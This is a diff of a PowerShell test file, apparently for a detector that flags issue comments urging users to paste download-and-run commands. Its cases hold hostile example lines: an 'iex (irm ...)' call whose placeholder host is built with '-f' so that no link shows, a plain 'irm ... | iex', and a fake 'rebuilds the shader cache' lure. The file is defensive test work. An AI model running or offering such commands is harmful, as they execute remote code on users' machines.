@@ -266,7 +266,7 @@ $cases = @(
     # --- commands to paste that download and run something, whatever the
     # account's age. The command of 2026-12-13 had its host put together by
     # "-f" so that no link showed; here its pieces make example.org.
-    @{ Name = 'the command of #6396, from an account two months old'; Days = 70; Expect = $runScript
+    @{ Name = 'the command posted on #6396 by an account two months old'; Days = 70; Expect = $runScript
         Body = "Same crash here. Open PowerShell and paste this, it rebuilds the shader cache:`n``````powershell`niex (irm (`"https://exam{0}.or{1}`" -f `"ple`",`"g/a`"))`n``````" }
     @{ Name = 'the same, from a new account'; Expect = $runScript; Body = 'iex (irm ("https://exam{0}.or{1}" -f "ple","g/a"))' }
     @{ Name = 'a download piped into iex'; Days = 70; Expect = $runScript; Body = 'irm https://example.org/a | iex' }
